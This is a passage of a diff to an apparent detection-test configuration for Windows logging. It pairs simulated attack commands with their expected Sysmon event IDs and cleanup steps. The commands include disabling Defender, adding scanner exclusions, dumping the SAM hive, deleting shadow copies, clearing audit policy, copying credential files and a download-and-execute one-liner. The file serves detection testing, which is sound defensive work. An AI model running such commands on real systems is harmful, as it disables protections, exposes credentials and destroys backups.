-      "do": "Set-MpPreference -DisableRealtimeMonitoring $false; Start-Sleep -Seconds 5; Set-MpPreference -DisableRealtimeMonitoring $true",
-      "expect": {
-        "id": 5001,
-        "has": []
-      }
+      "expect": ["win-defender-turned-off"],
+      "shows": [">5001</EventID>"]
     },
     {
       "family": "win-defender-detections",
       "goal": "malware-found",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "needs": {"roles": ["defender"]},
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; (Get-MpPreference).ExclusionPath | Where-Object { $_ } | ForEach-Object { Remove-MpPreference -ExclusionPath $_ }; Set-Content \"$env:SystemDrive\\{marker}\\sample.com\" ('X5O!P%@AP[4\\PZX54(P^)7CC)7}$' + 'EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*') -NoNewline; $last = (Get-Date).AddMinutes(1); do { Start-Sleep -Seconds 3; $scan = & \"$env:ProgramFiles\\Windows Defender\\MpCmdRun.exe\" -Scan -ScanType 3 -File \"$env:SystemDrive\\{marker}\\sample.com\" } until (\"$scan\" -match 'threats' -or (Get-Date) -gt $last); $scan"]
       ],
-      "as": "administrator, login",
-      "needs": "defender",
-      "do": "(Get-MpPreference).ExclusionPath | Where-Object { $_ } | ForEach-Object { Remove-MpPreference -ExclusionPath $_ }; Set-Content \"$work\\$mark.com\" ('X5O!P%@AP[4\\PZX54(P^)7CC)7}$' + 'EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*') -NoNewline; $last = (Get-Date).AddMinutes(1); do { Start-Sleep -Seconds 3; $scan = & \"$env:ProgramFiles\\Windows Defender\\MpCmdRun.exe\" -Scan -ScanType 3 -File \"$work\\$mark.com\" } until (\"$scan\" -match 'threats' -or (Get-Date) -gt $last); $scan",
-      "expect": {
-        "id": 1116,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["win-defender-detections"],
+      "shows": [">1116</EventID>", "{marker}"]
     },
     {
       "family": "include_hyperi_start_files",
       "goal": "ssh-key-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:ProgramData\\ssh\"; Set-Content \"$env:ProgramData\\ssh\\administrators_authorized_keys\" '#'"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$env:ProgramData\\ssh\\administrators_authorized_keys\"); Set-Content \"$env:ProgramData\\ssh\\administrators_authorized_keys\" '#'",
-      "undo": "Remove-Item \"$env:ProgramData\\ssh\\administrators_authorized_keys\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "administrators_authorized_keys"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:ProgramData\\ssh\\administrators_authorized_keys\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_start_files"],
+      "shows": [">11</EventID>", "administrators_authorized_keys"]
     },
     {
       "family": "include_hyperi_start_files",
       "goal": "python-startup-file-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\\site-packages\"; Set-Content \"$env:SystemDrive\\{marker}\\site-packages\\hyperi.pth\" '#'"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$work\\$mark\\site-packages\\hyperi.pth\"); Set-Content \"$work\\$mark\\site-packages\\hyperi.pth\" '#'",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_start_files"],
+      "shows": [">11</EventID>", "{marker}"]
     },
     {
       "family": "include_powershell_scripts",
       "goal": "person-shell-startup-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$HOME\\Documents\\WindowsPowerShell\"; Set-Content \"$HOME\\Documents\\WindowsPowerShell\\profile.ps1\" '#'"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"$HOME\\Documents\\WindowsPowerShell\"; Set-Content \"$HOME\\Documents\\WindowsPowerShell\\profile.ps1\" '#'",
-      "undo": "Remove-Item \"$HOME\\Documents\\WindowsPowerShell\\profile.ps1\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "WindowsPowerShell\\profile.ps1"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$HOME\\Documents\\WindowsPowerShell\\profile.ps1\" -Recurse -Force"]
+      ],
+      "expect": ["include_powershell_scripts"],
+      "shows": [">11</EventID>", "WindowsPowerShell\\profile.ps1"]
     },
     {
       "family": "include_powershell_changes",
       "goal": "shell-startup-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-Content \"$PSHOME\\profile.ps1\" '#'"]
       ],
-      "as": "administrator, login",
-      "do": "Set-Content \"$PSHOME\\profile.ps1\" '#'",
-      "undo": "Remove-Item \"$PSHOME\\profile.ps1\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "v1.0\\profile.ps1"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$PSHOME\\profile.ps1\" -Recurse -Force"]
+      ],
+      "expect": ["include_powershell_changes"],
+      "shows": [">11</EventID>", "v1.0\\profile.ps1"]
     },
     {
       "family": "AI agent hooks: Cursor configuration",
       "goal": "autorun-config-written",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\\.cursor\"; Set-Content \"$env:SystemDrive\\{marker}\\.cursor\\hooks.json\" '#'"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$work\\$mark\\.cursor\\hooks.json\"); Set-Content \"$work\\$mark\\.cursor\\hooks.json\" '#'",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["AI agent hooks: Cursor configuration"],
+      "shows": [">11</EventID>", "{marker}"]
     },
     {
       "family": "include_security_configuration_changes",
       "goal": "hosts-file-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$hosts = \"$env:SystemRoot\\System32\\drivers\\etc\\hosts\"; [IO.File]::WriteAllText($hosts, [IO.File]::ReadAllText($hosts) + \"`r`n# {marker}\")"]
       ],
-      "as": "administrator, login",
-      "do": "$hosts = \"$env:SystemRoot\\System32\\drivers\\etc\\hosts\"; [IO.File]::WriteAllText($hosts, [IO.File]::ReadAllText($hosts) + \"`r`n# $mark\")",
-      "undo": "$hosts = \"$env:SystemRoot\\System32\\drivers\\etc\\hosts\"; (Get-Content $hosts) -notlike \"*$mark*\" | Set-Content $hosts",
-      "expect": {
-        "id": 11,
-        "has": [
-          "etc\\hosts"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "$hosts = \"$env:SystemRoot\\System32\\drivers\\etc\\hosts\"; (Get-Content $hosts) -notlike '*{marker}*' | Set-Content $hosts"]
+      ],
+      "expect": ["include_security_configuration_changes"],
+      "shows": [">11</EventID>", "etc\\hosts"]
     },
     {
       "family": "include_shells",
       "goal": "ssh-program-replaced",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemRoot\\System32\\OpenSSH\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemRoot\\System32\\OpenSSH\\{marker}.exe\""]
       ],
-      "as": "administrator, login",
-      "do": "$ssh = \"$env:SystemRoot\\System32\\OpenSSH\"; $null = New-Item -ItemType Directory -Force $ssh; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$ssh\\$mark.exe\"",
-      "undo": "Remove-Item \"$env:SystemRoot\\System32\\OpenSSH\\$mark.exe\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "OpenSSH\\{mark}.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemRoot\\System32\\OpenSSH\\{marker}.exe\" -Recurse -Force"]
+      ],
+      "expect": ["include_shells"],
+      "shows": [">11</EventID>", "OpenSSH\\{marker}.exe"]
     },
     {
       "family": "include_shells",
       "goal": "service-program-replaced",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["cmd.exe", "/c", "mkdir", "C:\\Program Files\\{marker}"],
+        ["cmd.exe", "/c", "copy", "C:\\Windows\\System32\\label.exe", "C:\\Program Files\\{marker}\\service.exe"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"$env:ProgramFiles\\$mark\"; cmd.exe /c copy \"$env:SystemRoot\\System32\\label.exe\" \"$env:ProgramFiles\\$mark\\service.exe\"",
-      "undo": "Remove-Item \"$env:ProgramFiles\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 11,
-        "has": [
-          "{mark}\\service.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:ProgramFiles\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_shells"],
+      "shows": [">11</EventID>", "{marker}\\service.exe"]
     },
     {
       "family": "include_windows_root_certs",
       "goal": "trust-store-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; $cert = New-SelfSignedCertificate -DnsName {marker} -CertStoreLocation Cert:\\LocalMachine\\My; Export-Certificate -Cert $cert -FilePath \"$env:SystemDrive\\{marker}\\root.cer\"; Import-Certificate \"$env:SystemDrive\\{marker}\\root.cer\" -CertStoreLocation Cert:\\LocalMachine\\Root"]
       ],
-      "as": "administrator, login",
-      "do": "$cert = New-SelfSignedCertificate -DnsName $mark -CertStoreLocation Cert:\\LocalMachine\\My; Export-Certificate -Cert $cert -FilePath \"$work\\$mark.cer\"; Import-Certificate \"$work\\$mark.cer\" -CertStoreLocation Cert:\\LocalMachine\\Root",
-      "undo": "Get-ChildItem Cert:\\LocalMachine\\My, Cert:\\LocalMachine\\Root | Where-Object { $_.Subject -eq \"CN=$mark\" } | Remove-Item",
-      "expect": {
-        "id": 13,
-        "has": [
-          "Root\\Certificates"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Get-ChildItem Cert:\\LocalMachine\\My, Cert:\\LocalMachine\\Root | Where-Object { $_.Subject -eq 'CN={marker}' } | Remove-Item"],
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_windows_root_certs"],
+      "shows": [">13</EventID>", "Root\\Certificates"]
     },
     {
       "family": "include_dll_injection_at_process_launch",
       "goal": "preload-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "Set-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows' AppInit_DLLs ''"]
       ],
-      "as": "administrator, login",
-      "do": "Set-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows' AppInit_DLLs ''",
-      "expect": {
-        "id": 13,
-        "has": [
-          "AppInit_DLLs"
-        ]
-      }
+      "expect": ["include_dll_injection_at_process_launch"],
+      "shows": [">13</EventID>", "AppInit_DLLs"]
     },
     {
       "family": "include_hyperi_exact_techniques",
       "goal": "sign-in-method-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["reg.exe", "add", "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\{marker}", "/f"],
+        ["reg.exe", "copy", "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa", "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa", "/f"],
+        ["powershell.exe", "-NoProfile", "-Command", "$lsa = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'; Set-ItemProperty $lsa 'Notification Packages' (Get-ItemProperty $lsa).'Notification Packages'"]
       ],
-      "as": "administrator, login",
-      "do": "reg.exe add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\$mark\" /f; reg.exe copy HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa /f; $lsa = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'; Set-ItemProperty $lsa 'Notification Packages' (Get-ItemProperty $lsa).'Notification Packages'",
-      "undo": "reg.exe delete \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\$mark\" /f",
-      "expect": {
-        "id": 13,
-        "has": [
-          "Notification Packages"
-        ]
-      }
+      "undo": [
+        ["reg.exe", "delete", "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\{marker}", "/f"]
+      ],
+      "expect": ["include_hyperi_exact_techniques"],
+      "shows": [">13</EventID>", "Notification Packages"]
     },
     {
       "family": "include_windows_defender_tampering",
       "goal": "scanner-exclusion-added",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["reg.exe", "add", "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Exclusions\\Paths", "/v", "C:\\{marker}", "/d", "0", "/f"]
       ],
-      "as": "administrator, login",
-      "do": "reg.exe add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Exclusions\\Paths\" /v \"C:\\$mark\" /d 0 /f",
-      "undo": "reg.exe delete \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Exclusions\\Paths\" /v \"C:\\$mark\" /f",
-      "expect": {
-        "id": 13,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["reg.exe", "delete", "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Exclusions\\Paths", "/v", "C:\\{marker}", "/f"]
+      ],
+      "expect": ["include_windows_defender_tampering"],
+      "shows": [">13</EventID>", "{marker}"]
     },
     {
       "family": "include_windows_defender_tampering",
       "goal": "protection-turned-off",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["reg.exe", "add", "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", "/v", "DisableBehaviorMonitoring", "/t", "REG_DWORD", "/d", "1", "/f"]
       ],
-      "as": "administrator, login",
-      "do": "reg.exe add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v DisableBehaviorMonitoring /t REG_DWORD /d 1 /f",
-      "undo": "reg.exe delete \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v DisableBehaviorMonitoring /f",
-      "expect": {
-        "id": 13,
-        "has": [
-          "DisableBehaviorMonitoring"
-        ]
-      }
+      "undo": [
+        ["reg.exe", "delete", "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", "/v", "DisableBehaviorMonitoring", "/f"]
+      ],
+      "expect": ["include_windows_defender_tampering"],
+      "shows": [">13</EventID>", "DisableBehaviorMonitoring"]
     },
     {
       "family": "include_registry_hive_dump",
       "goal": "password-store-read",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["reg.exe", "save", "HKLM\\SAM", "C:\\{marker}.hiv", "/y"]
       ],
-      "as": "administrator, login",
-      "do": "reg.exe save HKLM\\SAM \"$work\\$mark.hiv\" /y",
-      "undo": "Remove-Item \"$work\\$mark.hiv\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}.hiv\" -Recurse -Force"]
+      ],
+      "expect": ["include_registry_hive_dump"],
+      "shows": [">1</EventID>", "{marker}"]
     },
     {
       "family": "include_shells",
       "goal": "service-starts-shell",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["sc.exe", "create", "{marker}", "binPath=", "C:\\Windows\\System32\\cmd.exe /c exit {marker}"],
+        ["sc.exe", "start", "{marker}"]
       ],
-      "as": "administrator, login",
-      "do": "sc.exe create $mark binPath= \"$env:SystemRoot\\System32\\cmd.exe /c exit $mark\"; sc.exe start $mark",
-      "undo": "sc.exe delete $mark",
-      "expect": {
-        "id": 1,
-        "has": [
-          "cmd.exe",
-          "services.exe",
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["sc.exe", "delete", "{marker}"]
+      ],
+      "expect": ["include_shells"],
+      "shows": [">1</EventID>", "Name='ParentImage'>C:\\Windows\\System32\\services.exe<", "exit {marker}"]
     },
     {
       "family": "include_uncommon_locations",
       "goal": "program-run-from-temp",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:PUBLIC\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:PUBLIC\\{marker}.exe\"; & \"$env:PUBLIC\\{marker}.exe\" /?"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$env:PUBLIC\\$mark.exe\"); Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:PUBLIC\\$mark.exe\"; & \"$env:PUBLIC\\$mark.exe\" /? | Out-Null",
-      "undo": "Remove-Item \"$env:PUBLIC\\$mark.exe\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:PUBLIC\\{marker}.exe\" -Recurse -Force"]
+      ],
+      "expect": ["include_uncommon_locations"],
+      "shows": [">1</EventID>", "\\{marker}.exe<"]
     },
     {
       "family": "include_hyperi_system_lookalikes",
       "goal": "system-lookalike-run",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemDrive\\{marker}\\svchost.exe\"; & \"$env:SystemDrive\\{marker}\\svchost.exe\" /?"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$work\\$mark\\svchost.exe\"); Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$work\\$mark\\svchost.exe\"; & \"$work\\$mark\\svchost.exe\" /? | Out-Null",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}\\svchost.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_system_lookalikes"],
+      "shows": [">1</EventID>", "\\{marker}\\svchost.exe<"]
     },
     {
       "family": "include_hyperi_remote_tools",
       "goal": "tunnel-run",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemDrive\\{marker}\\ngrok.exe\"; & \"$env:SystemDrive\\{marker}\\ngrok.exe\" /?"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$work\\$mark\\ngrok.exe\"); Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$work\\$mark\\ngrok.exe\"; & \"$work\\$mark\\ngrok.exe\" /? | Out-Null",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}\\ngrok.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_remote_tools"],
+      "shows": [">1</EventID>", "\\{marker}\\ngrok.exe<"]
     },
     {
       "family": "include_hyperi_remote_tools",
       "goal": "remote-support-tool-run",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemDrive\\{marker}\\AnyDesk.exe\"; & \"$env:SystemDrive\\{marker}\\AnyDesk.exe\" /?"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$work\\$mark\\AnyDesk.exe\"); Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$work\\$mark\\AnyDesk.exe\"; & \"$work\\$mark\\AnyDesk.exe\" /? | Out-Null",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}\\AnyDesk.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_remote_tools"],
+      "shows": [">1</EventID>", "\\{marker}\\AnyDesk.exe<"]
     },
     {
       "family": "include_hyperi_remote_tools",
       "goal": "sync-tool-run",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemDrive\\{marker}\\rclone.exe\"; & \"$env:SystemDrive\\{marker}\\rclone.exe\" /?"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force (Split-Path \"$work\\$mark\\rclone.exe\"); Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$work\\$mark\\rclone.exe\"; & \"$work\\$mark\\rclone.exe\" /? | Out-Null",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}\\rclone.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_remote_tools"],
+      "shows": [">1</EventID>", "\\{marker}\\rclone.exe<"]
     },
     {
       "family": "include_hyperi_remote_tools",
       "goal": "browser-debug-port-open",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$env:SystemDrive\\{marker}\\chrome.exe\"; & \"$env:SystemDrive\\{marker}\\chrome.exe\" --remote-debugging-port=9222 /?"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"$work\\$mark\"; Copy-Item \"$env:SystemRoot\\System32\\label.exe\" \"$work\\$mark\\chrome.exe\"; & \"$work\\$mark\\chrome.exe\" --remote-debugging-port=9222 /?",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}\\chrome.exe"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_hyperi_remote_tools"],
+      "shows": [">1</EventID>", "\\{marker}\\chrome.exe<"]
     },
     {
       "family": "include_shells",
       "goal": "home-mass-deleted",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["cmd.exe", "/c", "mkdir", "C:\\Users\\{marker}"],
+        ["cmd.exe", "/c", "rmdir", "/s", "/q", "C:\\Users\\{marker}"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"C:\\Users\\$mark\"; cmd.exe /c rmdir /s /q \"C:\\Users\\$mark\"",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["include_shells"],
+      "shows": [">1</EventID>", "rmdir /s /q C:\\Users\\{marker}"]
     },
     {
       "family": "include_shells",
       "goal": "login-file-copied",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "$null = New-Item -ItemType Directory -Force \"$env:SystemDrive\\{marker}\\.aws\"; Set-Content \"$env:SystemDrive\\{marker}\\.aws\\credentials\" '#'"],
+        ["cmd.exe", "/c", "copy", "C:\\{marker}\\.aws\\credentials", "C:\\{marker}\\copied"]
       ],
-      "as": "administrator, login",
-      "do": "$null = New-Item -ItemType Directory -Force \"$work\\$mark\\.aws\"; Set-Content \"$work\\$mark\\.aws\\credentials\" '#'; cmd.exe /c copy \"$work\\$mark\\.aws\\credentials\" \"$work\\$mark\\copied\"",
-      "undo": "Remove-Item \"$work\\$mark\" -Recurse -Force",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "undo": [
+        ["powershell.exe", "-NoProfile", "-Command", "Remove-Item \"$env:SystemDrive\\{marker}\" -Recurse -Force"]
+      ],
+      "expect": ["include_shells"],
+      "shows": [">1</EventID>", "copy C:\\{marker}\\.aws\\credentials"]
     },
     {
       "family": "include_hyperi_exact_techniques",
       "goal": "keychain-exported",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["certutil.exe", "-exportPFX", "-p", "a", "My", "{marker}", "C:\\{marker}.pfx"]
       ],
-      "as": "administrator, login",
-      "do": "certutil.exe -exportPFX -p a My $mark \"$work\\$mark.pfx\"",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["include_hyperi_exact_techniques"],
+      "shows": [">1</EventID>", "{marker}"]
     },
     {
       "family": "include_living_off_the_land",
       "goal": "backups-deleted",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["vssadmin.exe", "delete", "shadows", "/shadow={00000000-0000-0000-0000-000000000000}", "/quiet"]
       ],
-      "as": "administrator, login",
-      "do": "vssadmin.exe delete shadows /shadow='{00000000-0000-0000-0000-000000000000}' /quiet",
-      "expect": {
-        "id": 1,
-        "has": [
-          "delete shadows"
-        ]
-      }
+      "expect": ["include_living_off_the_land"],
+      "shows": [">1</EventID>", "delete shadows"]
     },
     {
       "family": "include_shells",
       "goal": "downloaded-script-run",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["powershell.exe", "-NoProfile", "-Command", "iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/{marker}')"]
       ],
-      "as": "administrator, login",
-      "do": "powershell.exe -NoProfile -Command \"iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/$mark')\"",
-      "expect": {
-        "id": 1,
-        "has": [
-          "{mark}"
-        ]
-      }
+      "expect": ["include_shells"],
+      "shows": [">1</EventID>", "{marker}"]
     },
     {
       "family": "include_disable_windows_auditing",
       "goal": "audit-rules-changed",
-      "levels": [
-        "low",
-        "medium",
-        "high"
+      "levels": ["low", "medium", "high"],
+      "do": [
+        ["auditpol.exe", "/clear", "/?"]
       ],
-      "as": "administrator, login",
-      "do": "auditpol.exe /clear /?",
-      "expect": {
-        "id": 1,
